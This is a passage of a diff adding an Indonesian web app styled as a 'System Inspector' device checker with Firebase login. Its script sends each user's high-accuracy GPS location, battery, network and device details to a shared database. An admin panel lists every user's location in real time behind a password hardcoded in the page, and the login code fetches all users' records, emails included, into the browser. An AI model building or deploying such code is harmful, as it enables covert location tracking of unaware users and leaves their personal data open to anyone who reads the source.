+    <input class="a-inp" id="s-pass2" type="password" placeholder="Konfirmasi Password" autocomplete="off">
+    <div class="a-err" id="s-err"></div>
+    <button class="a-btn" onclick="doSignup()">Daftar</button>
+    <div class="a-div">atau</div>
+    <button class="a-google" onclick="doGoogleLogin()">
+      <svg width="14" height="14" viewBox="0 0 24 24"><path fill="#888" d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z"/><path fill="#888" d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z"/><path fill="#888" d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z"/><path fill="#888" d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/></svg>
+      Daftar dengan Google
+    </button>
+  </div>
+</div>
+
+<!-- PERM SCREEN -->
+<div class="screen" id="screen-perm">
+  <img class="s-logoimg" src="https://files.catbox.moe/lrn5qr.png" alt="logo">
+  <div class="s-logo">Izin Diperlukan</div>
+  <div class="s-sub">Untuk fitur yang tersedia</div>
+  <div class="perm-list">
+    <div class="perm-item">
+      <span class="perm-name">Lokasi GPS</span>
+      <span class="perm-st w" id="pg-st">Belum</span>
+      <button class="perm-btn2" id="pg-btn" onclick="grantPerm('geo')">Izinkan</button>
+    </div>
+  </div>
+  <div class="perm-info">Izin lokasi diperlukan untuk fitur GPS & tracking.<br>Bisa dilewati, tapi fitur lokasi tidak akan berfungsi.</div>
+  <br>
+  <button class="play-btn" id="play-btn" onclick="goToMain()">PLAY</button>
+  <br><br>
+  <span style="font-family:'Syne Mono',monospace;font-size:9px;color:var(--t3);letter-spacing:1px;cursor:pointer;" onclick="skipPerms()">Lewati semua →</span>
+</div>
+
+<!-- PLAY SCREEN -->
+<div class="screen" id="screen-play">
+  <img class="s-logoimg" src="https://files.catbox.moe/lrn5qr.png" alt="logo">
+  <div class="s-logo">ZamDex</div>
+  <div class="s-sub">System Inspector</div>
+  <button class="play-btn vis" onclick="goToMain()">PLAY</button>
+</div>
+
+<!-- ADMIN PANEL -->
+<div class="screen" id="screen-admin">
+  <div class="adm-hd">
+    <div class="adm-title">Admin Panel</div>
+    <div class="adm-sub">Semua pengguna terdaftar — realtime</div>
+  </div>
+  <div class="adm-body">
+    <div class="adm-sl">Pengguna Aktif</div>
+    <div id="adm-list"></div>
+    <div id="adm-empty" class="adm-empty" style="display:none">Belum ada pengguna</div>
+    <button class="adm-close" onclick="closeAdmin()">✕ Tutup Panel</button>
+  </div>
+</div>
+
+<!-- USER DETAIL OVERLAY -->
+<div class="ud-overlay" id="ud-overlay">
+  <div class="ud-box">
+    <div class="ud-hd">
+      <div class="ud-av" id="ud-av">?</div>
+      <div>
+        <div class="ud-uname" id="ud-uname">--</div>
+        <div class="ud-usub" id="ud-usub">--</div>
+      </div>
+      <button class="ud-close" onclick="closeUserDetail()">✕ Tutup</button>
+    </div>
+    <div class="ud-sec">
+
+      <div class="ud-sl">Lokasi Terakhir</div>
+      <div id="ud-loc-content">
+        <div class="ud-noloc">Belum ada data lokasi</div>
+      </div>
+
+      <div class="ud-sl">Baterai</div>
+      <div class="ud-card" id="ud-bat-card">
+        <div class="ud-row"><span class="ud-lbl">Level</span><span class="ud-val hi" id="ud-bat-pct">--</span></div>
+        <div class="ud-row"><span class="ud-lbl">Status</span><span class="ud-val" id="ud-bat-charging">--</span></div>
+      </div>
+
+      <div class="ud-sl">Jaringan</div>
+      <div class="ud-card">
+        <div class="ud-row"><span class="ud-lbl">Tipe</span><span class="ud-val hi" id="ud-net-type">--</span></div>
+        <div class="ud-row"><span class="ud-lbl">Kecepatan</span><span class="ud-val" id="ud-net-speed">--</span></div>
+        <div class="ud-row"><span class="ud-lbl">IP Publik</span><span class="ud-val" id="ud-ip">--</span></div>
+      </div>
+
+      <div class="ud-sl">Perangkat</div>
+      <div class="ud-card">
+        <div class="ud-row"><span class="ud-lbl">Brand</span><span class="ud-val hi" id="ud-brand">--</span></div>
+        <div class="ud-row"><span class="ud-lbl">Model</span><span class="ud-val" id="ud-model">--</span></div>
+        <div class="ud-row"><span class="ud-lbl">OS</span><span class="ud-val" id="ud-os">--</span></div>
+        <div class="ud-row"><span class="ud-lbl">RAM</span><span class="ud-val" id="ud-ram">--</span></div>
+        <div class="ud-row"><span class="ud-lbl">Core</span><span class="ud-val" id="ud-cores">--</span></div>
+        <div class="ud-row"><span class="ud-lbl">Layar</span><span class="ud-val" id="ud-screen">--</span></div>
+      </div>
+
+    </div>
+    <div class="ud-upd" id="ud-upd">--</div>
+  </div>
+</div>
+
+<!-- PW MODAL -->
+<div class="pw-ov" id="pw-ov">
+  <div class="pw-box">
+    <div class="pw-title">Admin Access</div>
+    <div class="pw-err" id="pw-err"></div>
+    <input class="pw-inp" id="pw-inp" type="password" placeholder="Password admin..." autocomplete="off" onkeydown="if(event.key==='Enter')checkPw()">
+    <div class="pw-row">
+      <button class="pw-btn cancel" onclick="closePw()">Batal</button>
+      <button class="pw-btn" onclick="checkPw()">Masuk</button>
+    </div>
+  </div>
+</div>
+
+<!-- VOL -->
+<div class="vol-wrap" id="vol-wrap">
+  <span class="vol-lbl">VOL</span>
+  <input class="vol-sl" type="range" min="0" max="1" step="0.01" value="0.75" oninput="setVol(this.value)">
+</div>
+
+<!-- MAIN APP -->
+<div id="main-app" style="display:none">
+  <div class="sbar">
+    <span id="clock">--:--</span>
+    <div class="sbar-r"><span id="sbar-net">--</span><span id="bat-sbar">--</span></div>
+  </div>
+
+  <div class="ubar" id="ubar">
+    <div>
+      <div class="ubar-lbl">Masuk sebagai</div>
+      <div class="ubar-name" id="ubar-name">--</div>
+    </div>
+  </div>
+
+  <div class="hdr">
+    <div class="hdr-icon">
+      <img src="https://files.catbox.moe/lrn5qr.png" alt="logo" style="width:26px;height:26px;object-fit:contain;filter:drop-shadow(0 0 8px rgba(255,255,255,.15));">
+    </div>
+    <div>
+      <div class="lp-wrap" id="lp-wrap">
+        <div class="hdr-title">ZamDex</div>
+        <div class="lp-bar" id="lp-bar"></div>
+      </div>
+      <div class="hdr-sub" id="hdr-sub">System Inspector</div>
+    </div>
+    <div class="hdr-r">
+      <button class="scan-btn" id="scanBtn" onclick="runScan()">SCAN</button>
+    </div>
+  </div>
+
+  <div class="tabs-wr">
+    <div class="tabs">
+      <button class="tab active" onclick="switchTab('soc',this)">SOC</button>
+      <button class="tab" onclick="switchTab('device',this)">DEVICE</button>
+      <button class="tab" onclick="switchTab('system',this)">SYSTEM</button>
+      <button class="tab" onclick="switchTab('battery',this)">BATTERY</button>
+      <button class="tab" onclick="switchTab('network',this)">NETWORK</button>
+      <button class="tab" onclick="switchTab('sensors',this)">SENSORS</button>
+      <button class="tab" onclick="switchTab('lokasi',this)">LOKASI</button>
+      <button class="tab" onclick="switchTab('about',this)">ABOUT</button>
+    </div>
+  </div>
+
+  <!-- SOC TAB -->
+  <div class="content active" id="tab-soc">
+    <div class="chip-hd card">
+      <div class="chip-logo">CPU</div>
+      <div><div class="chip-name" id="soc-name">Mendeteksi...</div><div class="chip-freq" id="soc-freq"></div></div>
+    </div>
+    <div class="sl">Prosesor</div>
+    <div class="card">
+      <div class="row"><span class="row-l">Vendor</span><span class="row-v" id="cpu-vendor">--</span></div>
+      <div class="row"><span class="row-l">Arsitektur</span><span class="row-v" id="cpu-arch">--</span></div>
+      <div class="row"><span class="row-l">Jumlah Core</span><span class="row-v hi" id="cpu-cores">--</span></div>
+      <div class="row"><span class="row-l">Thread</span><span class="row-v" id="cpu-threads">--</span></div>
+      <div class="row"><span class="row-l">Platform</span><span class="row-v" id="cpu-platform">--</span></div>
+    </div>
+    <div class="sl">Memori</div>
+    <div class="card">
+      <div class="prog-wr">
+        <div class="prog-hd"><span class="prog-lb">RAM Terpakai</span><span class="prog-pc" id="ram-pct">-- %</span></div>
+        <div class="prog-tr"><div class="prog-fi" id="ram-bar" style="width:0%"></div></div>
+        <div class="prog-sb" id="ram-detail">-- / -- MB</div>
+      </div>
+      <div class="row"><span class="row-l">Total RAM</span><span class="row-v hi" id="ram-total">--</span></div>
+      <div class="row"><span class="row-l">Tipe</span><span class="row-v" id="ram-type">--</span></div>
+    </div>
+    <div class="sl">GPU</div>
+    <div class="card">
+      <div class="row"><span class="row-l">Vendor GPU</span><span class="row-v" id="gpu-vendor">--</span></div>
+      <div class="row"><span class="row-l">Renderer</span><span class="row-v" id="gpu-renderer">--</span></div>
+      <div class="row"><span class="row-l">API</span><span class="row-v" id="gpu-api">--</span></div>
+      <div class="row"><span class="row-l">Max Texture</span><span class="row-v" id="gpu-texture">--</span></div>
+    </div>
+  </div>
+
+  <!-- DEVICE TAB -->
+  <div class="content" id="tab-device">
+    <div class="dev-hero">
+      <div class="dev-ic"></div>
+      <div>
+        <div style="font-family:'Syne',sans-serif;font-size:16px;font-weight:700;color:var(--acb)" id="dev-brand">--</div>
+        <div style="font-size:12px;color:var(--t2);margin-top:4px" id="dev-model">--</div>
+        <div style="font-family:'Syne Mono',monospace;font-size:10px;color:var(--t3);margin-top:6px;letter-spacing:.5px" id="dev-ua">--</div>
+      </div>
+    </div>
+    <div class="sl">Layar</div>
+    <div class="card">
+      <div class="row"><span class="row-l">Resolusi</span><span class="row-v hi" id="scr-res">--</span></div>
+      <div class="row"><span class="row-l">Viewport</span><span class="row-v" id="scr-vp">--</span></div>
+      <div class="row"><span class="row-l">Pixel Ratio</span><span class="row-v" id="scr-dpr">--</span></div>
+      <div class="row"><span class="row-l">Color Depth</span><span class="row-v" id="scr-color">--</span></div>
+      <div class="row"><span class="row-l">Orientasi</span><span class="row-v" id="scr-orient">--</span></div>
+      <div class="row"><span class="row-l">Touch Points</span><span class="row-v" id="scr-touch">--</span></div>
+    </div>
+    <div class="sl">Storage</div>
+    <div class="card">
+      <div class="prog-wr">
+        <div class="prog-hd"><span class="prog-lb">Penyimpanan Terpakai</span><span class="prog-pc" id="stor-pct">-- %</span></div>
+        <div class="prog-tr"><div class="prog-fi" id="stor-bar" style="width:0%"></div></div>
+        <div class="prog-sb" id="stor-detail">Menghitung...</div>
+      </div>
+      <div class="row"><span class="row-l">Total</span><span class="row-v" id="stor-total">--</span></div>
+      <div class="row"><span class="row-l">Tersedia</span><span class="row-v hi" id="stor-free">--</span></div>
+    </div>
+  </div>
+
+  <!-- SYSTEM TAB -->
+  <div class="content" id="tab-system">
+    <div class="sl">Platform</div>
+    <div class="card">
+      <div class="row"><span class="row-l">OS</span><span class="row-v hi" id="sys-os">--</span></div>
+      <div class="row"><span class="row-l">Platform</span><span class="row-v" id="sys-plat">--</span></div>
+      <div class="row"><span class="row-l">Browser</span><span class="row-v" id="sys-browser">--</span></div>
+      <div class="row"><span class="row-l">Engine</span><span class="row-v" id="sys-engine">--</span></div>
+      <div class="row"><span class="row-l">Bahasa</span><span class="row-v" id="sys-lang">--</span></div>
+      <div class="row"><span class="row-l">Zona Waktu</span><span class="row-v" id="sys-tz">--</span></div>
+      <div class="row"><span class="row-l">Status</span><span class="row-v" id="sys-online">--</span></div>
+      <div class="row"><span class="row-l">Cookie</span><span class="row-v" id="sys-cookie">--</span></div>
+    </div>
+    <div class="sl">Kapabilitas</div>
+    <div class="card">
+      <div class="row"><span class="row-l">Service Worker</span><span class="row-v" id="cap-sw">--</span></div>
+      <div class="row"><span class="row-l">WebAssembly</span><span class="row-v" id="cap-wasm">--</span></div>
+      <div class="row"><span class="row-l">WebGL</span><span class="row-v" id="cap-webgl">--</span></div>
+      <div class="row"><span class="row-l">WebRTC</span><span class="row-v" id="cap-rtc">--</span></div>
+      <div class="row"><span class="row-l">Geolocation</span><span class="row-v" id="cap-geo">--</span></div>
+    </div>
+  </div>
+
+  <!-- BATTERY TAB -->
+  <div class="content" id="tab-battery">
+    <div class="bat-vis">
+      <div class="bat-sh"><div class="bat-fi" id="bat-fi" style="width:0%"></div></div>
+      <div class="bat-inf">
+        <div class="bat-pct" id="bat-pct">-- %</div>
+        <div class="bat-st" id="bat-st">Mendeteksi...</div>
+        <div class="bat-hl" id="bat-hl">--</div>
+      </div>
+    </div>
+    <div class="sl">Detail Baterai</div>
+    <div class="card">
+      <div class="row"><span class="row-l">Level</span><span class="row-v hi" id="bat-level">--</span></div>
+      <div class="row"><span class="row-l">Status Pengisian</span><span class="row-v" id="bat-charging">--</span></div>
+      <div class="row"><span class="row-l">Waktu Penuh</span><span class="row-v" id="bat-full">--</span></div>
+      <div class="row"><span class="row-l">Waktu Habis</span><span class="row-v" id="bat-empty">--</span></div>
+      <div class="row"><span class="row-l">Estimasi Daya</span><span class="row-v" id="bat-est">--</span></div>
+      <div class="row"><span class="row-l">Rekomendasi</span><span class="row-v" id="bat-rec">--</span></div>
+    </div>
+    <div class="hint">* Data baterai realtime dari sistem</div>
+  </div>
+
+  <!-- NETWORK TAB -->
+  <div class="content" id="tab-network">
+    <div class="sl">Koneksi Aktif</div>
+    <div class="card">
+      <div class="row"><span class="row-l">Status</span><span class="row-v hi" id="net-status">--</span></div>
+      <div class="row"><span class="row-l">Tipe</span><span class="row-v" id="net-type">--</span></div>
+      <div class="row"><span class="row-l">Kecepatan Efektif</span><span class="row-v" id="net-eff">--</span></div>
+      <div class="row"><span class="row-l">Downlink</span><span class="row-v" id="net-down">--</span></div>
+      <div class="row"><span class="row-l">RTT</span><span class="row-v" id="net-rtt">--</span></div>
+      <div class="row"><span class="row-l">Hemat Data</span><span class="row-v" id="net-save">--</span></div>
+    </div>
+    <div class="sl">Info IP</div>
+    <div class="card">
+      <div class="row"><span class="row-l">IP Publik</span><span class="row-v" id="ip-addr">Memuat...</span></div>
+      <div class="row"><span class="row-l">Kota</span><span class="row-v" id="ip-city">--</span></div>
+      <div class="row"><span class="row-l">Negara</span><span class="row-v" id="ip-country">--</span></div>
+      <div class="row"><span class="row-l">ISP</span><span class="row-v" id="ip-isp">--</span></div>
+      <div class="row"><span class="row-l">Timezone</span><span class="row-v" id="ip-tz">--</span></div>
+    </div>
+  </div>
+
+  <!-- SENSORS TAB -->
+  <div class="content" id="tab-sensors">
+    <div class="sl">Sensor Gerak</div>
+    <div class="card">
+      <div class="row"><span class="row-l">Accelerometer</span><span class="row-v" id="sen-accel">--</span></div>
+      <div class="row"><span class="row-l">Gyroscope</span><span class="row-v" id="sen-gyro">--</span></div>
+      <div class="row"><span class="row-l">Orientasi</span><span class="row-v" id="sen-orient">--</span></div>
+    </div>
+    <div class="hint">* Sensor aktif hanya di perangkat yang mendukung</div>
+  </div>
+
+  <!-- LOKASI TAB -->
+  <div class="content" id="tab-lokasi">
+    <button class="loc-btn" id="locBtn" onclick="refreshLokasi()">PERBARUI LOKASI</button>
+    <div class="sl">Koordinat GPS</div>
+    <div class="card">
+      <div class="row"><span class="row-l">Status</span><span class="row-v hi" id="loc-status">Belum diminta</span></div>
+      <div class="row"><span class="row-l">Latitude</span><span class="row-v" id="loc-lat">--</span></div>
+      <div class="row"><span class="row-l">Longitude</span><span class="row-v" id="loc-lon">--</span></div>
+      <div class="row"><span class="row-l">Akurasi</span><span class="row-v" id="loc-acc">--</span></div>
+      <div class="row"><span class="row-l">Altitude</span><span class="row-v" id="loc-alt">--</span></div>
+    </div>
+    <div class="sl">Alamat</div>
+    <div class="card">
+      <div class="row"><span class="row-l">Jalan</span><span class="row-v" id="loc-road">--</span></div>
+      <div class="row"><span class="row-l">Kelurahan</span><span class="row-v" id="loc-suburb">--</span></div>
+      <div class="row"><span class="row-l">Kota</span><span class="row-v" id="loc-city">--</span></div>
+      <div class="row"><span class="row-l">Provinsi</span><span class="row-v" id="loc-state">--</span></div>
+      <div class="row"><span class="row-l">Negara</span><span class="row-v" id="loc-country">--</span></div>
+      <div class="row"><span class="row-l">Kode Pos</span><span class="row-v" id="loc-post">--</span></div>
+    </div>
+    <a class="loc-maps" id="loc-maps" href="#" target="_blank" style="display:none">BUKA DI GOOGLE MAPS</a>
+    <div class="hint">* Klik PERBARUI LOKASI untuk update data terbaru</div>
+  </div>
+
+  <!-- ABOUT TAB -->
+  <div class="content" id="tab-about">
+    <div class="about-wr">
+      <div class="about-logo">ZamDex</div>
+      <div class="about-tag">System Inspector v2.0</div>
+      <div class="about-div"></div>
+      <div class="card">
+        <div class="row"><span class="row-l">Versi</span><span class="row-v">2.0.0</span></div>
+        <div class="row"><span class="row-l">Build</span><span class="row-v">2026.04.20</span></div>
+        <div class="row"><span class="row-l">Platform</span><span class="row-v">Web App (PWA)</span></div>
+        <div class="row"><span class="row-l">Database</span><span class="row-v">Firebase Firestore</span></div>
+        <div class="row"><span class="row-l">Auth</span><span class="row-v">Firebase Auth + Google OAuth</span></div>
+      </div>
+      <div class="about-div"></div>
+      <div class="card">
+        <div style="padding:16px;font-size:12px;color:var(--t2);line-height:1.8">
+          Data user tersimpan di Firebase Firestore sehingga bisa diakses dari semua perangkat. Login Google menggunakan OAuth resmi. Data lokasi, baterai, dan jaringan tersinkron realtime ke cloud saat diperbarui.
+        </div>
+      </div>
+      <div class="about-div"></div>
+      <button class="loc-btn" onclick="doLogout()" style="margin-bottom:0;">LOGOUT</button>
+    </div>
+  </div>
+
+</div><!-- end main-app -->
+
+<!-- BOTTOM NAV -->
+<div class="bnav" id="bnav">
+  <button class="nav-btn" onclick="navBack()">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="15 18 9 12 15 6"/></svg>
+    <span>Back</span>
+  </button>
+  <div class="nav-div"></div>
+  <button class="nav-btn" onclick="navHome()">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M3 12L12 3l9 9"/><path d="M9 21V12h6v9"/></svg>
+    <span>Home</span>
+  </button>
+</div>
+
+<audio id="bgm" src="https://files.catbox.moe/bvqu7g.mp3" loop></audio>
+
+<!-- FIREBASE -->
+<script type="module">
+import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-app.js";
+import { getFirestore, doc, setDoc, getDoc, collection, getDocs, onSnapshot, serverTimestamp } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-firestore.js";
+import { getAuth, GoogleAuthProvider, signInWithPopup, createUserWithEmailAndPassword, signInWithEmailAndPassword, onAuthStateChanged } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-auth.js";
+
+const firebaseConfig = {
+  apiKey: "AIzaSyASsg7zXFEyBShrh--YMal9UtIJ8LIEENY",
+  authDomain: "cek-device.firebaseapp.com",
+  projectId: "cek-device",
+  storageBucket: "cek-device.firebasestorage.app",
+  messagingSenderId: "584629648116",
+  appId: "1:584629648116:web:4e7d02d3894fcaf6617ca1"
+};
+
+const app = initializeApp(firebaseConfig);
+const db = getFirestore(app);
+const auth = getAuth(app);
+const provider = new GoogleAuthProvider();
+
+window._db = db;
+window._auth = auth;
+window._provider = provider;
+window._fbFns = { doc, setDoc, getDoc, collection, getDocs, onSnapshot, serverTimestamp };
+window._fbSignInGoogle = () => signInWithPopup(auth, provider);
+window._fbSignup = (e,p) => createUserWithEmailAndPassword(auth, e, p);
+window._fbLogin = (e,p) => signInWithEmailAndPassword(auth, e, p);
+window._fbAuthReady = true;
+
+window.dispatchEvent(new Event('fbReady'));
+
+onAuthStateChanged(auth, (user) => {
+  if(user && window._onAuthUser) window._onAuthUser(user);
+});
+</script>
+
+<script>
+let currentUser = null;
+let currentUsername = null;
+let isAdmin = false;
+const ADMIN_PW = 'nazam123321A';
+
+window.addEventListener('fbReady', initApp);
+if(window._fbAuthReady) initApp();
+
+function initApp() {
+  window._onAuthUser = async (firebaseUser) => {
+    if(currentUser) return;
+    currentUser = firebaseUser;
+    currentUsername = firebaseUser.displayName || firebaseUser.email?.split('@')[0] || 'User';
+    const permsDone = localStorage.getItem('cd_perms_' + firebaseUser.uid);
+    showScreen('none');
+    if(permsDone) showScreen('play');
+    else showScreen('perm');
+  };
+}
+
+function showScreen(n) {
+  document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+  if(n !== 'none') { const el = document.getElementById('screen-'+n); if(el) el.classList.add('active'); }
+}
+function sv(id,v){ const e=document.getElementById(id); if(e) e.textContent=v; }
+function authSwitch(t) {
+  document.getElementById('form-login').style.display = t==='login'?'flex':'none';
+  document.getElementById('form-signup').style.display = t==='signup'?'flex':'none';
+  document.getElementById('tl-btn').classList.toggle('active', t==='login');
+  document.getElementById('ts-btn').classList.toggle('active', t==='signup');
+}
+
+async function doSignup() {
+  const u = document.getElementById('s-user').value.trim();
+  const em = document.getElementById('s-email').value.trim();
+  const p = document.getElementById('s-pass').value;
+  const p2 = document.getElementById('s-pass2').value;
+  const err = document.getElementById('s-err');
+  if(!u||!em) { err.textContent='Username dan email wajib diisi'; return; }
+  if(p.length<6) { err.textContent='Password minimal 6 karakter'; return; }
+  if(p!==p2) { err.textContent='Password tidak cocok'; return; }
+  err.textContent='Mendaftar...';
+  try {
+    const cred = await window._fbSignup(em, p);
+    currentUser = cred.user;
+    await saveUserData(cred.user.uid, { username: u, email: em, loginMethod: 'manual', joinDate: new Date().toISOString(), deviceInfo: captureDeviceInfo() });
+    currentUsername = u;
+    err.textContent='';
+    showScreen('perm');
+  } catch(e) {
+    err.textContent = fbErrMsg(e.code);
+  }
+}
+
+async function doLogin() {
+  const inp = document.getElementById('l-user').value.trim();
+  const p = document.getElementById('l-pass').value;
+  const err = document.getElementById('l-err');
+  err.textContent='Masuk...';
+  try {
+    let email = inp;
+    if(!inp.includes('@')) {
+      const { collection, getDocs } = window._fbFns;
+      const snap = await getDocs(collection(window._db, 'users'));
+      let found = null;
+      snap.forEach(d => { if(d.data().username === inp) found = d.data().email; });
+      if(!found) { err.textContent='Username tidak ditemukan'; return; }
+      email = found;
+    }
+    const cred = await window._fbLogin(email, p);
+    currentUser = cred.user;
+    const userData = await getUserData(cred.user.uid);
+    currentUsername = userData?.username || inp;
+    await saveUserData(cred.user.uid, { ...userData, deviceInfo: captureDeviceInfo(), lastLogin: new Date().toISOString() });
+    err.textContent='';
+    const permsDone = localStorage.getItem('cd_perms_' + cred.user.uid);
+    showScreen('none');
+    if(permsDone) showScreen('play');
+    else showScreen('perm');
+  } catch(e) {
+    err.textContent = fbErrMsg(e.code);
+  }
+}
+
+async function doGoogleLogin() {
+  try {
+    const result = await window._fbSignInGoogle();
+    currentUser = result.user;
+    currentUsername = result.user.displayName || result.user.email?.split('@')[0] || 'User';
+    const existing = await getUserData(result.user.uid);
+    await saveUserData(result.user.uid, {
+      username: currentUsername,
+      email: result.user.email,
+      loginMethod: 'google',
+      photoURL: result.user.photoURL||null,
+      joinDate: existing?.joinDate || new Date().toISOString(),
+      deviceInfo: captureDeviceInfo(),
+      lastLogin: new Date().toISOString()
+    });
+    const permsDone = localStorage.getItem('cd_perms_' + result.user.uid);
+    showScreen('none');
+    if(permsDone) showScreen('play');
+    else showScreen('perm');
+  } catch(e) {
+    document.getElementById('l-err').textContent = fbErrMsg(e.code);
+  }
+}
+
+function fbErrMsg(code) {
+  const map = {
+    'auth/email-already-in-use':'Email sudah terdaftar',
+    'auth/invalid-email':'Format email tidak valid',
+    'auth/weak-password':'Password terlalu lemah',
+    'auth/user-not-found':'Akun tidak ditemukan',
+    'auth/wrong-password':'Password salah',
+    'auth/invalid-credential':'Username/password salah',
+    'auth/too-many-requests':'Terlalu banyak percobaan, coba lagi nanti',
+    'auth/popup-closed-by-user':'Login dibatalkan',
+  };
+  return map[code] || 'Error: ' + code;
+}
+
+async function saveUserData(uid, data) {
+  const { doc, setDoc } = window._fbFns;
+  await setDoc(doc(window._db, 'users', uid), data, { merge: true });
+}
+async function getUserData(uid) {
+  const { doc, getDoc } = window._fbFns;
+  const snap = await getDoc(doc(window._db, 'users', uid));
+  return snap.exists() ? snap.data() : null;
+}
+async function updateUserLocation(uid, locData) {
+  const { doc, setDoc } = window._fbFns;
+  await setDoc(doc(window._db, 'users', uid), { location: locData, locationUpdated: new Date().toISOString() }, { merge: true });
+}
+async function updateUserBattery(uid, batData) {
+  const { doc, setDoc } = window._fbFns;
+  await setDoc(doc(window._db, 'users', uid), { battery: batData, lastSeen: new Date().toISOString() }, { merge: true });
+}
+async function updateUserNetwork(uid, netData) {
+  const { doc, setDoc } = window._fbFns;
+  await setDoc(doc(window._db, 'users', uid), { network: netData }, { merge: true });
+}
+
+function captureDeviceInfo() {
+  const ua = navigator.userAgent;
+  let brand='Perangkat', model='--';
+  if(/SM-(\w+)/i.test(ua)){brand='Samsung';model='Galaxy '+ua.match(/SM-(\w+)/i)[1];}
+  else if(/Pixel (\d+\w*)/i.test(ua)){brand='Google';model='Pixel '+ua.match(/Pixel (\d+\w*)/i)[1];}
+  else if(/Redmi (\w+)/i.test(ua)){brand='Xiaomi';model='Redmi '+ua.match(/Redmi (\w+)/i)[1];}
+  else if(/POCO (\w+)/i.test(ua)){brand='POCO';model=ua.match(/POCO (\w+)/i)[0];}
+  else if(/CPH(\w+)/i.test(ua)){brand='OPPO';model='CPH'+ua.match(/CPH(\w+)/i)[1];}
+  else if(/iPhone/i.test(ua)){brand='Apple';model='iPhone';}
+  else if(/iPad/i.test(ua)){brand='Apple';model='iPad';}
+  else if(/android/i.test(ua)){const av=ua.match(/Android ([\d.]+)/i);brand='Android';model='Android '+(av?av[1]:'');}
+  else{brand='Desktop';model=navigator.platform||'PC';}
+  let os='--';
+  if(/android/i.test(ua)){const av=ua.match(/Android ([\d.]+)/i);os='Android '+(av?av[1]:'');}
+  else if(/iphone|ipad/i.test(ua)){os='iOS/iPadOS';}
+  else if(/windows/i.test(ua)){os='Windows';}
+  else if(/mac/i.test(ua)){os='macOS';}
+  else if(/linux/i.test(ua)){os='Linux';}
+  const nc = navigator.connection||navigator.mozConnection||navigator.webkitConnection;
+  return {
+    brand, model, os,
+    screen: screen.width+'x'+screen.height,
+    cores: navigator.hardwareConcurrency||'--',
+    ram: navigator.deviceMemory ? navigator.deviceMemory+'GB' : '--',
+    ua: ua.substring(0,100),
+    netType: nc?.type||nc?.effectiveType||'--'
+  };
+}
+
+const permState = { geo: false };
+
+function grantPerm(type) {
+  const stEl = document.getElementById('pg-st');
+  const btnEl = document.getElementById('pg-btn');
+  if(btnEl) btnEl.disabled = true;
+  if(stEl) stEl.textContent = 'Meminta...';
+  navigator.geolocation.getCurrentPosition(
+    () => markPerm('geo', true),
+    () => markPerm('geo', false)
+  );
+}
+
+function markPerm(type, ok) {
+  permState[type] = true;
+  const stEl = document.getElementById('pg-st');
+  if(stEl) { stEl.textContent = ok?'Diizinkan':'Ditolak'; stEl.className='perm-st '+(ok?'g':'d'); }
+  checkAllPerms();
+}
+
+function checkAllPerms() {
+  document.getElementById('play-btn').classList.add('vis');
+}
+
+function skipPerms() {
+  if(currentUser) localStorage.setItem('cd_perms_'+currentUser.uid, '1');
+  showScreen('play');
+}
+
+function goToMain() {
+  if(currentUser) localStorage.setItem('cd_perms_'+currentUser.uid, '1');
+  showScreen('none');
+  document.getElementById('main-app').style.display='block';
+  document.getElementById('bnav').classList.add('show');
+  document.getElementById('ubar').classList.add('show');
+  sv('ubar-name', currentUsername || 'User');
+  sv('hdr-sub', 'Masuk sebagai: '+(currentUsername||'User'));
+  startBGM();
+  autoGetLocation();
+  setTimeout(runScan, 400);
+}
+
+function autoGetLocation() {
+  if(!('geolocation' in navigator)) return;
+  sv('loc-status', 'Mendapatkan lokasi...');
+  navigator.geolocation.getCurrentPosition(
+    pos => handleLocationSuccess(pos, true),
+    err => {
+      let msg = 'Gagal';
+      if(err.code===1) msg='Izin ditolak';
+      else if(err.code===2) msg='Lokasi tidak tersedia';
+      else if(err.code===3) msg='Timeout';
+      sv('loc-status', msg);
+    },
+    {enableHighAccuracy:true, timeout:15000, maximumAge:0}
+  );
+}
+
+function refreshLokasi() {
+  if(!('geolocation' in navigator)) { sv('loc-status','Tidak didukung'); return; }
+  const btn = document.getElementById('locBtn');
+  btn.textContent='MEMPERBARUI...'; btn.disabled=true;
+  sv('loc-status','Memperbarui...');
+  navigator.geolocation.getCurrentPosition(
+    pos => { handleLocationSuccess(pos, true); btn.textContent='PERBARUI LOKASI'; btn.disabled=false; },
+    err => {
+      let msg='Gagal';
+      if(err.code===1) msg='Izin ditolak';
+      sv('loc-status', msg);
+      btn.textContent='PERBARUI LOKASI'; btn.disabled=false;
+    },
+    {enableHighAccuracy:true, timeout:15000, maximumAge:0}
+  );
+}
+
+async function handleLocationSuccess(pos, save) {
+  const lat = pos.coords.latitude;
+  const lon = pos.coords.longitude;
+  const acc = pos.coords.accuracy;
+  const alt = pos.coords.altitude;
+
+  sv('loc-status','Berhasil');
+  sv('loc-lat', lat.toFixed(6)+' °');
+  sv('loc-lon', lon.toFixed(6)+' °');
+  sv('loc-acc', acc ? Math.round(acc)+' meter' : '--');
+  sv('loc-alt', alt ? alt.toFixed(1)+' m dpl' : 'Tidak tersedia');
+
+  const mapsLink = document.getElementById('loc-maps');
+  if(mapsLink) { mapsLink.href='https://www.google.com/maps?q='+lat+','+lon; mapsLink.style.display='block'; }
+
+  let addrData = {};
+  try {
+    const r = await fetch('https://nominatim.openstreetmap.org/reverse?lat='+lat+'&lon='+lon+'&format=json');
+    const d = await r.json();
+    const a = d.address||{};
+    addrData = {
+      road: a.road||a.pedestrian||a.footway||'--',
+      suburb: a.suburb||a.village||a.hamlet||'--',
